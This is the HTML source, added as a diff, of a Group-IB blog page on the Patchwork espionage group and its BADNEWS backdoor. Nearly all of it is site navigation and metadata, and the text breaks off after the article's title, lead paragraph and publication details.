@@ -1,0 +1,2500 @@
+<!DOCTYPE html>
+
+<html lang="en-US">
+<head>
+<meta charset="utf-8"/>
+<meta content="IE=edge" http-equiv="X-UA-Compatible"/>
+<meta content="width=device-width, initial-scale=1.0" name="viewport"/>
+<meta content="Blog" name="content_type"/>
+<meta content="TI" name="product"/>
+<meta content="GLOBAL" name="location"/>
+<meta content="2026" name="release_year"/>
+
+
+<!-- Google Tag Manager -->
+
+<!-- End Google Tag Manager -->
+
+<!-- OneTrust Cookies Consent Notice start for group-ib.com -->
+
+
+<!-- OneTrust Cookies Consent Notice end for group-ib.com -->
+<meta content="index, follow, max-image-preview:large, max-snippet:-1, max-video-preview:-1" name="robots">
+<!-- This site is optimized with the Yoast SEO Premium plugin v29.0 (Yoast SEO v29.0) - https://yoast.com/product/yoast-seo-premium-wordpress/ -->
+<title>Patchwork Exposed: Revealing the Tradecraft and Operations | Group-IB Blog</title>
+<meta content="Group-IB Threat Intelligence researchers uncovered two exposed workspaces attributed to Patchwork, revealing links to multiple cyberespionage campaigns delivering the BADNEWS backdoor and providing insights into the group's tactics, tooling, and infrastructure." name="description">
+
+<meta content="en_US" property="og:locale">
+<meta content="article" property="og:type">
+<meta content="Patchwork Exposed: Revealing the Tradecraft and Operations" property="og:title">
+<meta content="Group-IB Threat Intelligence researchers uncovered two exposed workspaces attributed to Patchwork, revealing links to multiple cyberespionage campaigns delivering the BADNEWS backdoor and providing insights into the group's tactics, tooling, and infrastructure." property="og:description">
+<meta content="https://www.group-ib.com/blog/patchwork-exposed/" property="og:url">
+<meta content="Group-IB" property="og:site_name"/>
+<meta content="https://www.facebook.com/groupibHQ" property="article:publisher"/>
+<meta content="https://www.group-ib.com/wp-content/uploads/facebook_-1200x630-2026-12-03t091846.330.png" property="og:image"/>
+<meta content="1800" property="og:image:width"/>
+<meta content="945" property="og:image:height"/>
+<meta content="image/png" property="og:image:type"/>
+<meta content="summary_large_image" name="twitter:card"/>
+<meta content="Group-IB Threat Intelligence researchers uncovered two exposed workspaces attributed to Patchwork, revealing links to multiple cyberespionage campaigns delivering the BADNEWS backdoor and providing insights into the group's tactics, tooling, and infrastructure." name="twitter:description"/>
+<meta content="@GroupIB" name="twitter:site"/>
+
+<!-- / Yoast SEO Premium plugin. -->
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+<meta content="https://www.group-ib.com/wp-content/uploads/96x96.png" name="msapplication-TileImage"/>
+
+
+
+</meta></meta></meta></meta></meta></meta></meta></head>
+<body>
+<div class="header">
+<div class="main-nav__report">
+<div class="container-fluid">
+<div class="row">
+<div class="main-nav__report-wrapper col-8 offset-4 col-sm-8 offset-sm-4 col-xs-16 offset-xs-0">
+<div class="main-nav__report-title">
+<div class="title-h6 text-center">Report an incident</div>
+</div>
+<div class="main-nav__report-content">
+<p class="body2">Get 24/7 incident response assistance from our global team</p>
+<div class="main-nav__report-contacts body2">
+<ul>
+<li>APAC: <a class="body2" href="tel:+6531594398">+65 3159 4398</a></li>
+<li>EU &amp; NA: <a class="body2" href="tel:++31208905559">+31 20 890 55 59</a></li>
+<li>MEA: <a class="body2" href="tel:+97145406400"> +971 4 540 6400</a></li>
+<li>LATAM: <a class="body2" href="tel:+56227547379"> +56 2 275 473 79</a></li>
+</ul>
+</div>
+<div class="main-nav__report-form">
+<div class="header-hs-form">
+
+
+</div>
+</div>
+</div>
+<a class="main-nav__report-close"></a>
+</div>
+</div>
+</div>
+</div>
+<div class="main-nav" id="main-nav">
+<div class="container-fluid">
+<div class="row main-nav__elements">
+<div class="main-nav__logo">
+<a href="/"></a>
+</div>
+<div class="main-nav__dropdown--mobile">
+<ul class="main-nav__menu-list">
+<li class="main-nav__menu-item main-nav__menu-item--products">
+<div class="body2">Products<span></span></div>
+<div class="main-nav__dropdown main-nav__new-drop main-nav__fw">
+<div class="main-nav__submenu">
+<a class="main-nav_futured" href="/products/unified-risk-platform/">
+<div class="main-nav_futured-image">
+
+</div>
+<div class="main-nav_futured-content">
+<div class="title-h6 text-white mb-8">The Unified Risk Platform</div>
+<p class="body1 mb-8">Prevent breaches, fraud, and brand abuse with intelligence-driven solutions powered by a single platform</p>
+</div>
+</a>
+<a class="main-nav_futured last-futured" href="/integrations/">
+<div class="main-nav_futured-image">
+
+</div>
+<div class="main-nav_futured-content">
+<div class="title-h6 text-white mb-8">Integrations</div>
+<p class="body1 mb-8">Enhance your portfolio by integrating Group-IB solutions</p>
+</div>
+</a>
+<div class="main-nav__container">
+<div class="title-h5 light-blue-gradient mb-16">Products</div>
+<ul class="main-nav__submenu-list">
+<li class="main-nav__submenu-item">
+<a href="/products/threat-intelligence/">
+
+<p class="main-nav__submenu-itemname">Threat Intelligence</p>
+</a>
+</li>
+<li class="main-nav__submenu-item">
+<a href="/products/attack-surface-management/">
+
+<p class="main-nav__submenu-itemname">Attack Surface Management</p>
+</a>
+</li>
+<li class="main-nav__submenu-item">
+<a href="/products/fraud-protection/">
+
+<p class="main-nav__submenu-itemname">Fraud Protection</p>
+</a>
+</li>
+<li class="main-nav__submenu-item">
+<a href="/products/digital-risk-protection/">
+
+<p class="main-nav__submenu-itemname">Digital Risk Protection</p>
+</a>
+</li>
+<li class="main-nav__submenu-item">
+<a href="/products/managed-xdr/">
+
+<p class="main-nav__submenu-itemname">Managed XDR</p>
+</a>
+</li>
+<li class="main-nav__submenu-item">
+<a href="/products/business-email-protection/">
+
+<p class="main-nav__submenu-itemname">Business Email Protection</p>
+</a>
+</li>
+<li class="main-nav__submenu-item">
+<a href="/products/cyber-fraud-intelligence-platform/">
+
+<p class="main-nav__submenu-itemname">Cyber Fraud Intelligence<br class="br-xs-none"/> Platform</p>
+</a>
+</li>
+<li class="main-nav__submenu-item">
+<a href="/products/cloud-security-posture-management/">
+
+<p class="main-nav__submenu-itemname">Cloud Security Posture<br class="br-xs-none"/> Management</p>
+</a>
+</li>
+</ul>
+</div>
+<div class="main-nav__container">
+<div class="title-h5 light-blue-gradient mb-16">Free Tools</div>
+<ul class="main-nav__submenu-list">
+<li class="main-nav__submenu-item">
+<a href="/services/email-protection-audit-program/">
+
+<p class="main-nav__submenu-itemname">Email Protection Audit Program</p>
+</a>
+</li>
+<li class="main-nav__submenu-item xl-none">
+</li>
+<li class="main-nav__submenu-item">
+<a href="https://trebuchet.gibthf.com/?tab=network" target="_blank">
+
+<p class="main-nav__submenu-itemname">Network Protection Assessment</p>
+</a>
+</li>
+<li class="main-nav__submenu-item xl-none">
+</li>
+<li class="main-nav__submenu-item">
+<a href="/tools/malware-reports/">
+
+<p class="main-nav__submenu-itemname">Malware Reports</p>
+</a>
+</li>
+
+</ul>
+</div>
+</div>
+<div class="main-nav__silver">
+<div class="main-nav__silver-content">
+<div class="title-h4 text-white mb-8">Integrations</div>
+<p class="body1 mb-8">
+                    Enhance your portfolio by integrating
+                    Group-IB solutions
+                  </p>
+<a class="link-arrow-text light-blue-gradient" href="/integrations/">Learn more <span class="link-arrow link-arrow-gradient"></span></a>
+</div>
+
+</div>
+</div>
+</li>
+<li class="main-nav__menu-item main-nav__menu-item--services">
+<div class="body2">Services<span></span></div>
+<div class="main-nav__dropdown main-nav__new-drop main-nav__fw-service">
+<div class="main-nav__submenu">
+<a class="main-nav_futured" href="/services/service-retainer/">
+<div class="main-nav_futured-image">
+
+</div>
+<div class="main-nav_futured-content">
+<div class="title-h6 text-white mb-8">Services Retainer</div>
+<p class="body1 mb-8">From emergency support to strategic resilience in one agreement</p>
+<span class="link-arrow-text light-blue-gradient">Learn more <span class="link-arrow link-arrow--xs-sm link-arrow--color"></span></span>
+</div>
+</a>
+<div class="main-nav__container main-nav__container--grid">
+<div class="main-nav__fw-service--item">
+<div class="main-nav__submenu-title title-h5">Assessment</div>
+<ul class="main-nav__submenu-list">
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/services/incident-response-readiness-assessment/">Incident Response Readiness Assessment</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/services/penetration-testing/">Penetration Testing</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/services/vulnerability-assessment/">Vulnerability Assessment</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/services/red-teaming/">Red Teaming</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/services/purple-teaming/">Purple Teaming</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/services/compromise-assessment/">Compromise Assessment</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/services/ai-red-teaming/">AI Red Teaming</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/services/soc-assessment/">SOC Assessment</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/services/tabletop-exercise/">Tabletop Exercises</a></li>
+</ul>
+</div>
+<div class="main-nav__fw-service--item">
+<div class="main-nav__submenu-title title-h5">Development</div>
+<ul class="main-nav__submenu-list">
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/services/soc-consulting/">SOC Consulting</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/services/threat-landscape/">Threat Landscape</a></li>
+</ul>
+</div>
+<div class="main-nav__fw-service--item">
+<div class="main-nav__submenu-title title-h5">Response</div>
+<ul class="main-nav__submenu-list">
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/services/incident-response/">Incident Response</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/services/incident-response-retainer/">Incident Response Retainer</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/services/digital-forensics/">Digital Forensics</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/services/gulf-regional-threat-readiness-program/">Regional Threat Readiness Program</a></li>
+</ul>
+</div>
+<div class="main-nav__fw-service--item">
+<div class="main-nav__submenu-title title-h5">Training</div>
+<ul class="main-nav__submenu-list">
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/services/technical-training-programs/">Training for Technical Specialists</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/services/master-classes/management-master-classes/">Management Masterclasses</a></li>
+</ul>
+</div>
+<div class="main-nav__fw-service--item">
+<div class="main-nav__submenu-title title-h5">Hi-Tech Crime Investigation</div>
+<ul class="main-nav__submenu-list">
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/services/cyber-investigation/">Cyber Investigation</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/services/investigation-subscription/">Investigation Subscription</a></li>
+</ul>
+</div>
+</div>
+</div>
+</div>
+</li>
+<li class="main-nav__menu-item main-nav__menu-item--services1">
+<div class="body2">Solutions<span></span></div>
+<div class="main-nav__dropdown main-nav__new-drop main-nav__fw-solutions">
+<div class="main-nav__submenu mobile-horizontal-scroll__list">
+<div class="main-nav__container first-cont">
+<div class="main-nav__submenu-title title-h5">Solutions by Role</div>
+<ul class="main-nav__submenu-list">
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/ciso/">CISO</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/head-of-fraud/">Head of Fraud</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/head-of-brand-protection/">Head of Brand Protection</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/head-of-threat-intelligence/">Head of Threat Intelligence</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/soc-manager/">SOC Manager</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/security-analyst/">Security Analyst</a></li>
+</ul>
+</div>
+<div class="main-nav__container no-border">
+<div class="main-nav__submenu-title title-h5">Solutions by Use Case</div>
+<div class="main-nav__container--grid">
+<div class="mobile-horizontal-scroll__item">
+<ul class="main-nav__submenu-list">
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/data-leak-detection/">Data Leak Detection</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/ransomware-protection/">Ransomware Protection</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/phishing-and-scam-protection/">Phishing and Scam Protection</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/bot-protection/">Bot Protection</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/products/business-email-protection/">Business Email Protection</a></li>
+</ul>
+</div>
+<div class="mobile-horizontal-scroll__item">
+<ul class="main-nav__submenu-list">
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/dark-web-and-deep-web-monitoring/">Dark Web and Deep Web Monitoring</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/building-cti-program/">Building CTI Program</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/vulnerability-management/">Vulnerability Management</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/supply-chain-attacks/">Supply Chain Attacks</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/network-security/">Network Security</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/data-centers/">Data Center Security</a></li>
+</ul>
+</div>
+</div>
+</div>
+<div class="main-nav__container">
+<div class="main-nav__submenu-title title-h5">Solutions by Industry</div>
+<div class="main-nav__container--grid no-border">
+<div class="mobile-horizontal-scroll__item">
+<ul class="main-nav__submenu-list">
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/law-enforcement/">Law Enforcement</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/regulatory-compliance/">Regulatory Compliance</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/ecommerce-and-retail/">Retail and e-Commerce</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/crypto/">Crypto Industry</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/government/">Governments</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/telecom-and-service-providers/">Telecom and Service Providers</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/online-gambling-and-betting/">Online Gambling and Betting</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/financial-services/">Financial Services</a></li>
+</ul>
+</div>
+<div class="mobile-horizontal-scroll__item">
+<ul class="main-nav__submenu-list">
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/insurance-industry/">Insurance Sector</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/operational-technology-and-iot-security/">OT/ICS Cybersecurity</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/manufacturing-industry/">Manufacturing Industry</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/small-and-medium-business/">Small and Medium Business</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/oil-gas/">Oil and Gas</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/saas/">SaaS</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/energy-and-utility/">Energy and Utility</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/healthcare/">Healthcare</a></li>
+</ul>
+</div>
+</div>
+</div>
+</div>
+<div class="main-nav__silver silver-with-slider">
+<div class="main-nav__silver-content">
+<div class="mobile-horizontal-scroll__item">
+<div class="main-nav__submenu-title title-h5">Solutions by Role</div>
+<ul class="main-nav__submenu-list">
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/ciso/">CISO</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/head-of-fraud/">Head of Fraud</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/head-of-brand-protection/">Head of Brand Protection</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/head-of-threat-intelligence/">Head of Threat Intelligence</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/soc-manager/">SOC Manager</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/solutions/security-analyst/">Security Analyst</a></li>
+</ul>
+</div>
+</div>
+<div class="swiper-nav-slider swiper">
+<div class="swiper-wrapper">
+<div class="swiper-slide">
+<div class="nav-slider__item">
+
+<div class="nav-slider__item-content">
+<a class="subtitle mb-8" href="/solutions/ransomware-protection/">Outrunning ransomware</a>
+<p class="body1 mb-8">Ransomware spreads quickly across networks, exploiting vulnerabiliti...</p>
+<a class="link-arrow-text light-blue-gradient" href="/solutions/ransomware-protection/">Explore solutions <span class="link-arrow link-arrow-gradient"></span></a>
+</div>
+</div>
+</div>
+<div class="swiper-slide">
+<div class="nav-slider__item">
+
+<div class="nav-slider__item-content">
+<a class="subtitle mb-8" href="/solutions/data-leak-detection/">Data Leaks</a>
+<p class="body1 mb-8">Implement proven secure data practices along with a comprehen...</p>
+<a class="link-arrow-text light-blue-gradient" href="/solutions/data-leak-detection/">Explore solutions <span class="link-arrow link-arrow-gradient"></span></a>
+</div>
+</div>
+</div>
+<div class="swiper-slide">
+<div class="nav-slider__item">
+
+<div class="nav-slider__item-content">
+<a class="subtitle mb-8" href="/solutions/dark-web-and-deep-web-monitoring/">Dark Web Monitoring</a>
+<p class="body1 mb-8">Effectively safeguard your business assets against unseen risks...</p>
+<a class="link-arrow-text light-blue-gradient" href="/solutions/dark-web-and-deep-web-monitoring/">Explore solutions <span class="link-arrow link-arrow-gradient"></span></a>
+</div>
+</div>
+</div>
+</div>
+<div class="swiper-pagination"></div>
+</div>
+</div>
+</div>
+</li>
+<li class="main-nav__menu-item main-nav__menu-item--whygib">
+<div class="body2">Why Group-IB<span></span></div>
+<div class="main-nav__dropdown">
+<div class="main-nav__submenu main-nav__small">
+<ul class="main-nav__submenu-list">
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/competitor-hub/">Competitor Hub</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/resources/certificates/">Certificates</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/resources/success-stories/">Success Stories</a></li>
+</ul>
+</div>
+</div>
+</li>
+<li class="main-nav__menu-item main-nav__menu-item--resources">
+<div class="body2">Resources<span></span></div>
+<div class="main-nav__dropdown main-nav__new-drop main-nav__fw-resources">
+<div class="main-nav__submenu mobile-horizontal-scroll__list">
+<div class="main-nav_futured__wrapper mobile-horizontal-scroll__item">
+<a class="main-nav_futured" href="/resources/">
+<div class="main-nav_futured-image">
+
+</div>
+<div class="main-nav_futured-content">
+<div class="title-h5 text-white mb-8">The world of cybersecurity in one place </div>
+<p class="body text-white mb-8">Discover our resource center</p>
+<div>
+<span class="link-arrow-text light-blue-gradient">Discover our resource center <span class="link-arrow link-arrow-gradient"></span></span>
+</div>
+</div>
+</a>
+<a class="main-nav_futured last-futured" href="/ai-hub/">
+<div class="main-nav_futured-image">
+
+</div>
+<div class="main-nav_futured-content">
+<div class="title-h5 text-white mb-8">AI Cybersecurity Hub</div>
+<p class="body text-white mb-8">Your guide to AI innovation, adoption, and acceleration in cybersecurity</p>
+</div>
+</a>
+</div>
+<div class="main-nav__container main-nav__container--grid main-nav__container--grid--col1 main-nav__container--grid--col2--md no-border">
+<div class="main-nav__resources__links mobile-horizontal-scroll__item main-nav__list-wrapper main-nav__list-wrapper--row">
+<ul class="main-nav__submenu-list">
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/resources/research-hub/">Research Hub</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/resources/knowledge-hub/">Knowledge Hub</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/resources/webinars/">Webinars</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/masked-actors/">Masked Actors</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/resources/podcasts/">Podcasts</a></li>
+</ul>
+<ul class="main-nav__submenu-list">
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/top-investigations/">Investigations</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/faq/">FAQ</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/resources/ransomware-notes/">Ransomware Notes</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/landing/cybercrime-fighters-club">Cybercrime Fighters Club</a></li>
+</ul>
+</div>
+<div class="mobile-horizontal-scroll__item main-nav__resources__card">
+<div class="main-nav__resources__card__img">
+
+</div>
+<div class="main-nav__resources__card__desc">
+<div>
+<div class="subtitle text-white mb-8">Before Fraud Transacts</div>
+<p class="mb-8">Modern fraud isn't an event. It's an industrialised campaign that begins weeks before the payment.
+                          The transaction is where fraud ends, not where it happens. This paper shows how to disrupt the campaign weeks before the payment, not document it after.</p>
+</div>
+<a class="link-arrow-text light-blue-gradient" href="/landing/before-fraud-transacts/">Learn more <span class="link-arrow link-arrow-gradient"></span></a>
+</div>
+</div>
+</div>
+</div>
+<div class="main-nav__silver">
+<div class="main-nav__silver-content">
+<a class="title-h5 text-white mb-8" href="/ai-hub/" style="color:#fff !important;">AI Cybersecurity Hub</a>
+<p class="body text-white mb-8 mt-8">
+                      Your guide to AI innovation, adoption, and acceleration in cybersecurity
+                    </p>
+<a class="link-arrow-text light-blue-gradient" href="/ai-hub/">Learn more <span class="link-arrow link-arrow-gradient"></span></a>
+</div>
+</div>
+</div>
+</li>
+<li class="main-nav__menu-item main-nav__menu-item--blog">
+<a href="/blog/">
+<div class="body2">Blog<span></span></div>
+</a>
+</li>
+<li class="main-nav__menu-item main-nav__menu-item--company">
+<div class="body2">Company<span></span></div>
+<div class="main-nav__dropdown">
+<div class="main-nav__submenu main-nav__small">
+<ul class="main-nav__submenu-list">
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/about-us/">About Group-IB</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/team/">Team</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/services/cert/">CERT-GIB</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/careers/">Careers</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/careers/internship/">Internship</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/academic-alliance/">Academic Alliance</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/sustainability/">Sustainability</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/media-center/">Media Center</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/contacts/">Contact</a></li>
+</ul>
+</div>
+</div>
+</li>
+<li class="main-nav__menu-item main-nav__menu-item--partners">
+<div class="body2">Partners<span></span></div>
+<div class="main-nav__dropdown">
+<div class="main-nav__submenu main-nav__small">
+<ul class="main-nav__submenu-list">
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/partner-program/">Partner Program</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/mssp-and-mdr-partner-program/">MSSP and MDR Partner Program</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/technology-partners/">Technology Partners</a></li>
+<li class="main-nav__submenu-item"><a class="main-nav__submenu-itemname" href="/partners/">Partner Locator</a></li>
+</ul>
+</div>
+</div>
+</li>
+</ul>
+<ul class="main-nav__actions">
+<li class="main-nav__action main-nav__action--blog">
+<a href="/subscriptions/managed-xdr/">
+<div class="body2">Subscription Plans</div>
+<span class="link-arrow link-arrow--xs-sm link-arrow--color main-nav__action--arrow"></span>
+</a>
+</li>
+<li class="main-nav__action main-nav__action--blog">
+<a href="/blog/">
+<div class="body2">Blog</div>
+<span class="link-arrow link-arrow--xs-sm link-arrow--color main-nav__action--arrow"></span>
+</a>
+</li>
+<li class="main-nav__action main-nav__report-opener main-nav__under-search">
+<a>
+<div class="body2">Report an incident</div>
+<span class="link-arrow link-arrow--xs-sm link-arrow--color main-nav__action--arrow"></span>
+</a>
+</li>
+<li class="main-nav__action main-nav__under-search">
+<a href="/talk-to-sales/">
+<div class="body2">Talk to sales</div>
+<span class="link-arrow link-arrow--xs-sm link-arrow--color main-nav__action--arrow"></span>
+</a>
+</li>
+<!--
+          <li class="main-nav__action main-nav__search-opener"><a class="main-nav__under-search"><div class="body2">Search</div></a></li>
+          <div class="main-nav__search">
+            <div class="main-nav__search-close"></div>
+          </div>
+          -->
+<li class="main-nav__s-icon">
+<a class="open-search-popup" href="javascript:;"></a>
+<a class="close-search-popup hidden" href="javascript:;"></a>
+</li>
+<li class="main-nav__action">
+<a class="button main-nav__sign-in button--outline button--sm" href="https://sso.group-ib.com/" target="_blank">
+<span class="effect slide-up"><span class="effect__label">Sign in</span><span aria-hidden="true" class="effect__label">Sign in</span></span>
+</a>
+</li>
+</ul>
+</div>
+<div class="main-nav__mobile-toggles">
+<div class="main-nav__s-icon-mobile">
+<a class="open-search-popup" href="javascript:;"></a>
+<a class="close-search-popup hidden" href="javascript:;"></a>
+</div>
+<a class="main-nav__mobile-menu"></a>
+</div>
+</div>
+</div>
+</div>
+<div class="search-popup" id="popup">
+<div class="popup-content">
+<form action="https://www.group-ib.com/" class="search-form" id="" method="get" role="search">
+<input id="search-input" name="s" placeholder="Search" type="search" value=""/>
+<button class="search-button" type="submit"></button>
+</form> </div>
+</div>
+
+ </div>
+<div class="theme-container">
+<div class="container-fluid single-competitor-hub single-competitor-hub--article">
+<div class="row">
+<div class="c-16">
+<div class="single-competitor-hub__backlink single-competitor-hub__backlink--sticky mb-32 mb-md-64">
+<a class="single-competitor-hub__back k2-subtitle2" href="/blog/">← Blog</a>
+<div class="single-competitor-hub__toggles-mobile">
+<div class="post-info__toggle toc-toggle"></div>
+<div class="post-info__toggle share-toggle"></div>
+<div class="post-info__toggle theme-toggle"></div>
+</div>
+<div class="toc-dropdown">
+<div class="toc-dropdown__list" id="post-navigation__wrapper"></div>
+</div>
+<div class="share-widget share-widget-mobile">
+<div class="share-widget__wrapper">
+<div class="share-widget__cross share-toggle"></div>
+<div class="share-widget__title k2-title-h5">Share this page</div>
+<p class="share-widget__text caption">Found it interesting? Don't hesitate to share it to wow your friends or colleagues</p>
+<div class="new-share-icons">
+<a class="new-share-icons__item" href="https://twitter.com/intent/tweet?text=Patchwork Exposed: Revealing the Tradecraft and Operations&amp;url=https://www.group-ib.com/blog/patchwork-exposed/"></a>
+<a class="new-share-icons__item" href="https://www.facebook.com/sharer/sharer.php?u=https://www.group-ib.com/blog/patchwork-exposed/&amp;quote=Patchwork Exposed: Revealing the Tradecraft and Operations"></a>
+<a class="new-share-icons__item" href="https://t.me/share/url?url=https://www.group-ib.com/blog/patchwork-exposed/&amp;text=Patchwork Exposed: Revealing the Tradecraft and Operations"></a>
+<a class="new-share-icons__item" href="https://www.linkedin.com/sharing/share-offsite/?url=https://www.group-ib.com/blog/patchwork-exposed/"></a>
+<a class="new-share-icons__item" data-action="share/whatsapp/share" href="https://api.whatsapp.com/send?text=https://www.group-ib.com/blog/patchwork-exposed/"></a>
+</div>
+<div class="share-url">
+<input id="share-url-mobile" type="text"/>
+<div class="share-url__copy"></div>
+</div>
+</div>
+</div>
+</div>
+<div id="competitor-hub-content">
+<div class="competitor-hub-section competitor-hub-section--article-hero">
+<div class="competitor-hub-article-hero">
+
+<h1 class="competitor-hub-article-hero__title k2-title-h2">Patchwork Exposed: Revealing the Tradecraft and Operations</h1>
+</div>
+</div>
+<div class="competitor-hub-progress competitor-hub-progress--sticky">
+<div class="competitor-hub-progress__bar" id="competitor-hub-progress-bar"></div>
+</div>
+<div class="row competitor-hub-article__row">
+<div class="c-16 c-md-9 c-lg-9 c-xl-9 competitor-hub-article__main">
+<div class="competitor-hub-section competitor-hub-article-intro">
+<div class="competitor-hub-article-intro__lead k2-title-h4">Group-IB Threat Intelligence researchers uncovered two exposed workspaces attributed to Patchwork, revealing links to multiple cyberespionage campaigns delivering the BADNEWS backdoor and providing insights into the group's tactics, tooling, and infrastructure.</div>
+<div class="competitor-hub-article-intro__meta">
+<div class="competitor-hub-article-intro__meta-item">
+<div class="competitor-hub-article-intro__meta-label k2-body2">Published</div>
+<div class="competitor-hub-article-intro__meta-value k2-body2">December 3, 2026</div>
+</div>
+<div class="competitor-hub-article-intro__meta-item">
+<div class="competitor-hub-article-intro__meta-label k2-body2">Reading time</div>
+<div class="competitor-hub-article-intro__meta-value k2-body2">36 min</div>
+</div>
+<div class="competitor-hub-article-intro__meta-item">
+<div class="competitor-hub-article-intro__meta-label k2-body2">Key area</div>
+<div class="competitor-hub-article-intro__meta-value k2-body2">Advanced Persistent Threats</div>
+</div>
+<div class="competitor-hub-article-intro__meta-item">
+<div class="competitor-hub-article-intro__meta-label k2-body2">Key words</div>
